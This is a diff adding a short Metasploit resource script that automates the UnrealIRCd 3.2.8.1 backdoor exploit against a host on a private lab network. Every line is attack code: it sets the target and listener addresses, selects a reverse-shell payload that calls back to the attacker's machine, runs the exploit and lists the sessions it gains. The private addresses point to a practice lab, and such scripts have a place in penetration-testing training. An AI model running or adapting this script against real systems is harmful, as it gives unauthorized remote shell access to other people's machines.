@@ -1,0 +1,10 @@
+setg RHOSTS 192.168.56.20
+setg LHOST 192.168.56.10
+setg LPORT 4445
+use exploit/unix/irc/unreal_ircd_3281_backdoor
+set RPORT 6697
+set PAYLOAD cmd/unix/reverse
+run
+sleep 20
+sessions -l
+exit -y
